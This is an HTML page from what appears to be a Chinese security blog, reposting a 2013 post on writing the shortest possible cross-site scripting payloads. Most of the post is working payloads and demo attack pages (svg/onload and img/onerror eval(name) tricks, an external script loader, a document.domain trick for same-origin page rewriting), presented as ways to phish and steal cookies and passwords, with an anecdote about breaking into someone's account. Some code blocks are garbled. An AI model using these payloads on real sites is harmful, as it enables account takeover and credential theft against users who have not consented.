@@ -1,0 +1,270 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Short XSS · Lucas&#39;s Blog</title>
+  
+  <link rel="icon" type="image/svg+xml" href="assets/lucas-glyph.svg">
+  <link rel="stylesheet" href="tokens/fonts.css">
+  <link rel="stylesheet" href="tokens/colors.css">
+  <link rel="stylesheet" href="tokens/typography.css">
+  <link rel="stylesheet" href="tokens/spacing.css">
+  <link rel="stylesheet" href="tokens/base.css">
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.9/dist/katex.min.css" integrity="sha384-n8MVd4RsNIU0tAv4ct0nTaAbDJwPJzDEaqSD1odI+WdtXRGWt2kTvGFasHpSy3SV" crossorigin="anonymous">
+  <link rel="stylesheet" href="site.css">
+  <link rel="alternate" type="application/rss+xml" title="Lucas&#39;s Blog" href="feed.xml">
+  
+</head>
+<body>
+  <div class="pub">
+    <nav class="pub-nav">
+      <a class="pub-brand" href="index.html">
+        <img src="assets/lucas-glyph.svg" alt="">
+        <span class="name">Lucas&#39;s Blog</span>
+      </a>
+      <div class="pub-nav-links">
+        <a href="index.html" >文章</a>
+        <a href="archive.html" >归档</a>
+        
+        <a href="about.html" >关于</a>
+        
+      </div>
+    </nav>
+
+    
+<article class="art-page">
+  <a class="back-link" href="index.html">← 返回全部文章</a>
+  <div class="art-head">
+    <p class="art-eyebrow">Misc · 2013年8月21日</p>
+    <h1 class="art-title">Short XSS</h1>
+  </div>
+  
+  
+  <div class="art-cover">
+    <img src="/media/cover_short-xss.jpg" alt="" loading="lazy" onerror="this.style.display='none'">
+  </div>
+  
+  <div class="art-inner">
+    <p class="art-byline">2013年8月21日 — Lucas · 7 分钟阅读</p>
+    <div class="prose"><p>文章作者：xsscript(原网名Crackkay)</p>
+<h3>0x00 背景</h3>
+<p>关键时候长度不够怎么办？</p>
+<p>在实际的情况中如果你不够长怎么办呢？看医生？吃药？做手术？。。。。。。。。。。。。。。算了，既然自身硬件不足，那么就把缺点变优点吧。熟话说：小是小威力好。</p>
+<p>熟话说的好，要能长能短，收放自如。在很多的情况中，我们构造的语句是被限制在一定的字符数内。所以这个就是考验你能短的时候能不能短，能长的时候能不能长的时候到了。</p>
+<h3>0x01 现实中的悲剧</h3>
+<p>这是一个活生生的悲剧，一个平台上面，一个二逼朋友有妹子的平台账号，但是二逼朋友想进妹子的QQ空间，用平台的备注插QQ-XSS代码，但是因为限制的字符太短，最终抱头痛哭。于是就有了下图所发生：</p>
+<p><img src="/media/8ceed5d549a3_1.jpg" alt="1" /></p>
+<h3>0x02 怎么变”短”</h3>
+<p><code>&quot;&gt;alert(1)</code></p>
+<p>.............................27 letters?</p>
+<h4>Alert(1)? No Run?</h4>
+<h3>Impossible?</h3>
+<h3>No!</h3>
+<p>在实际情况中，可以通过&lt;h1&gt;短向量或者其他的短向量去测试存在XSS的地方，为什么可以这样？HTML是一门”不太严格”的解释语言，即使没有，很多浏览器也照样可以解释为</p>
+<pre><code>&lt;h1&gt;xss
+
+可以解释为:
+
+&lt;h1&gt;xss&lt;/h1&gt;
+</code></pre>
+<p>S1:</p>
+<p><img src="/media/13167165ee4b_2.jpg" alt="2" /></p>
+<p>S2:</p>
+<p><img src="/media/29fafa7e35d7_3.jpg" alt="3" /></p>
+<p>S3：</p>
+<p><img src="/media/2d7ab7ca0d0b_4.jpg" alt="4" /></p>
+<p>但是如果在攻击的时候，我往往需要用到很多标签、属性来达到我们的目的。下面列出一些比较猥琐的利用</p>
+<p><code>&lt;svg/onload=domain=id&gt;</code></p>
+<p>S1:在chrome浏览器存在一个同域读取漏洞，为什么说同域呢？</p>
+<p>S2:在chrome下如果我们访问www.baidu.com，通过控制台来设置一下域为空，document.domain=&quot;&quot;，就会出现以下的错误。</p>
+<p><img src="/media/656afa0fda04_5.jpg" alt="5" /></p>
+<p>S3:为什么说chrome浏览器存在一个同域读取漏洞呢?下面我们通过访问www.baidu.com.来访问一下（com后面还有一个.）并设置一下域为空</p>
+<p><code>document.domain=&quot;&quot;</code>设置结果就会出现以下图片所示。</p>
+<p><img src="/media/778addce28c8_6.jpg" alt="6" /></p>
+<p>S4:这个怎么利用？</p>
+<p>首先说一个问题，就是说，在同域的情况下，DOM是互通的。就相当于我a可以写b的，b也可以同样写a的。那我们该怎么来利用呢？我们可以干很多事情，比如说重写页面钓鱼，或者盗取同域Cookie。下面我就用Chrome的控制台来演示一下这个内容读取漏洞。</p>
+<p>S5:先来看看两段代码：</p>
+<p>本地构造的攻击页面如下：</p>
+<pre><code>&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+　　&lt;body&gt;
+    &lt;h1&gt;这是a.com./12.html&lt;/h1&gt;
+    &lt;svg/onload=domain=id&gt;
+　　&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>存在缺陷的XSS页面如下：</p>
+<pre><code>&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+　　&lt;body&gt;
+    &lt;h1&gt;这是b.com./11.html&lt;/h1&gt;
+　　  &lt;svg/onload=domain=id&gt;
+　　&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>S6:下面我们通过访问我们构造的攻击页面，也就是<code>a.com./12.html</code>，然后读取domain看看，结果如下图：</p>
+<p><img src="/media/ac6ac0c7ef4d_7.jpg" alt="7" /></p>
+<p>S7:然后我们在控制台里面用window.open()方法打开打开存在缺陷的XSS页面.然后同样用domain查看域.</p>
+<p><img src="/media/85b0c1bc886e_8.jpg" alt="8" /></p>
+<p>S8:我们从上面就可以查看出，现在a.com.和b.com.都是处于同一域下面，那么就可以实现DOM相通的概念了。</p>
+<p>S9:通过DOM重写页面测试，测试结果如下图：</p>
+<p><img src="/media/f7903a3f43ef_9.jpg" alt="9" /></p>
+<p>S10:其实这个方法的用处很多，比如说我找到XXX的XSS页面，我通过把域置空，然后在自己站上构造一个页面，怎么构造就要看你的思维了，通过同域的DOM操作，可以钓鱼的方式盗取COOKIE、密码等。</p>
+<p><code>&lt;svg/onload=eval(name)&gt;</code></p>
+<p>S1:先把代码文译一下：</p>
+<p><code>&lt;svg/onload=eval(window.name)&gt;</code></p>
+<p>S2:这一段代码通过svg载入的时候执行onload事件，执行的时候通过windows.name传递给eval执行，如果我们自己构造一个攻击页面，然后传递的XSS代码呢？下面看一段代码：</p>
+<p>本地构造的攻击页面：</p>
+<pre><code>&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+　　&lt;body&gt;
+    [http://11.html](http://11.html)
+　　&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>存在缺陷的XSS页面：</p>
+<pre><code>&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+　&lt;body&gt;
+    &lt;svg/onload=eval(name)&gt;
+　&lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>S3:然后运行页面，测试结果如下：</p>
+<p><img src="/media/57f5e8c7a0d4_10.jpg" alt="10" /></p>
+<p><code>&lt;i/onclick=URL=name&gt;</code></p>
+<p>S1:上面的代码文译一下：</p>
+<p><code>&lt;i/onclick=document.URL=window.name&gt;</code></p>
+<p>S2:其实这段代码和上一段差不多多少，这里就不截图了，简单的讲解一下。通过点击执行事件把window.name的内容给document.URL然后执行javascript代码。那么我们可以怎么利用呢？</p>
+<p>存在缺陷的XSS页面如下：</p>
+<pre><code>&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+    &lt;body&gt;
+        &lt;i/onclick=URL=name&gt;
+    &lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>本地构造的攻击页面如下：</p>
+<pre><code>&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+    &lt;body&gt;
+        [http://11.html](http://11.html)
+    &lt;/body&gt;
+&lt;/html&gt;
+&lt;img src=x onerror=eval(name)&gt;
+</code></pre>
+<p>S1:先把代码文译一下：</p>
+<p><code>&lt;img src=x onerror=eval(window.name)&gt;</code></p>
+<p>S2:邪恶的eval又来了。通过img元素的src属性出错，执行onerror事件，通过邪恶的eval执行window.name里面的代码。</p>
+<p>S3:那我们怎么来实现呢？</p>
+<p>本地构造的攻击页面如下：</p>
+<pre><code>&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+    &lt;body&gt;
+        [http://11.html](http://11.html)
+    &lt;/body&gt;
+站长统计
+存在缺陷的XSS页面如下：
+
+&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+    &lt;body&gt;
+        &lt;img src=&quot;s.sx&quot; onerror=eval(name) /&gt;
+    &lt;/body&gt;
+&lt;/html&gt;
+</code></pre>
+<p>其实有很多用法，当然你也可以直接:</p>
+<p><code>&lt;img src=x onerror=eval(alert(1)) /&gt;</code></p>
+<p>还可以</p>
+<p><code>&lt;img src=x onerror=eval(变量) /&gt;</code></p>
+<p><img src="/media/b84609676063_12.jpg" alt="12" /></p>
+<p>还可以通过调用元素属性，或者是程序员自写的js代码</p>
+<p><img src="/media/b2d12eb17aed_13.jpg" alt="13" /></p>
+<pre><code>&lt;img src=x onerror=with(body)createElement('script').src='[JS地址]'&gt;
+</code></pre>
+<p>S1:通过img元素的src属性出错，执行onerror事件.</p>
+<p>S2:用with定位到body，通过DOM的一个createElement方法创建一个script元素，并使用script的src属性指向需要调用的外部js文件。从而达到攻击的目的。</p>
+<p>S3:这个就不讲解了，都应该能够看懂</p>
+<p>0x03 实例</p>
+<p>下面引用长谷川的PPT的一部分（此PPT引用经过作者同意）</p>
+<p><img src="/media/4a75ab4dcbb9_15.jpg" alt="15" /></p>
+<p>通过查看源代码：</p>
+<p>地址：</p>
+<pre><code>https://*.live.com/?param=&gt;&lt;h1&gt;XSSed&lt;/h1&gt;&lt;!--#!html
+&lt;!-- Version: &quot;13.000.20177.00&quot; Server: BAYIDSLEG1C38; DateTime: 2012/05/01 15:13:23 --&gt;
+&lt;input type=&quot;hidden&quot; value=&quot;MESSAGE: A potentially dangerous Request.QueryString value was detected from the client (param=&quot;&gt;&lt;h1&gt;XSSed&lt;/h1&gt;&lt;!--&quot;).
+SOURCE: System.Web FORM:&quot; /&gt;
+</code></pre>
+<p>找出了XSS的原因是由错误消息引起的XSS</p>
+<p>然后通过攻击者自己构造的页面构造XSS，并成功实现。</p>
+<pre><code class="language-html">&lt;iframe src=&quot;target&quot; name=&quot;javascript:alert(1)&quot;&gt;
+（或者使用JavaScript的window.open）
+</code></pre>
+<p>最终：作者通过21个字符实现XSS（关于实现的方法请见上面的一些比较猥琐的利用元素标签）</p>
+<p>代码为：</p>
+<pre><code class="language-javascript">&gt;&lt;i/onclick=URL=name&gt;
+当然22个字符也有很多方法(//后面为我们构造的代码开始) 20 Letters
+
+&lt;input type=hidden value=//&gt;&lt;i/onclick=URL=name&gt;
+22 Letters
+
+&lt;input type=hidden value=&quot;//&quot;&gt;&lt;i/onclick=URL=name&gt;&quot;&gt;
+17 Letters
+
+&lt;input type=text value= //onclick=URL=name&gt;
+</code></pre>
+<p><img src="/media/2689bf41565c_16.jpg" alt="16" /></p>
+<p>0x04 挑战最”短”</p>
+<p>这个活动是国外一个网站发布的，名为XSS challenge，大家有兴趣可以讨论一下</p>
+<p>19 Letters</p>
+<pre><code>&lt;x/x=&amp;{eval(name)};
+</code></pre>
+<p>22 Letters</p>
+<pre><code>&lt;svg/onload=eval(name)
+</code></pre>
+<p>最短的javascript执行代码，考验你”短”的时候到了</p>
+<pre><code class="language-bash">10 Letters eval(name)
+9 Letters eval(URL)
+8 Letters URL=name
+6 Letters $(URL)
+</code></pre>
+<p>0x05 总结</p>
+<p>Javascript是一门很好玩的解释型语言，每次去研究这些XSS点的时候会有很多乐趣，你越不相信这个点有XSS，那么就越要去研究这个点是否有XSS。</p>
+<p>其实呢~~~这些技术可以称为猥琐流。。。因为不是按正常的逻辑思维是想不到这些的，除非那些思想很猥琐的人。</p>
+<p>欢迎你加入猥琐这个团队，让我们一起猥琐吧。</p>
+</div>
+    
+  </div>
+</article>
+
+
+    <footer class="pub-footer">
+      <div class="inner">© Lucas&#39;s Blog · 2026</div>
+    </footer>
+  </div>
+
+  <script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.9/dist/katex.min.js" integrity="sha384-XjKyOOlGwcjNTAIQHIpgOno0Hl1YQqzUOEleOLALmuqehneUG+vnGctmUb0ZY0l8" crossorigin="anonymous"></script>
+  <script async src="https://platform.twitter.com/widgets.js" charset="utf-8"></script>
+  <script>
+    (function () {
+      function renderMath() {
+        if (!window.katex) return;
+        var nodes = document.querySelectorAll('.ka-inline,.ka-block');
+        for (var k = 0; k < nodes.length; k++) {
+          var el = nodes[k];
+          if (el.getAttribute('data-done')) continue;
+          var tex = decodeURIComponent(el.getAttribute('data-tex') || '');
+          try {
+            window.katex.render(tex, el, { displayMode: el.classList.contains('ka-block'), throwOnError: false });
+            el.setAttribute('data-done', '1');
+          } catch (e) { el.textContent = tex; }
+        }
+      }
+      if (document.readyState !== 'loading') renderMath();
+      else document.addEventListener('DOMContentLoaded', renderMath);
+      window.addEventListener('load', renderMath);
+    })();
+  </script>
+</body>
+</html>
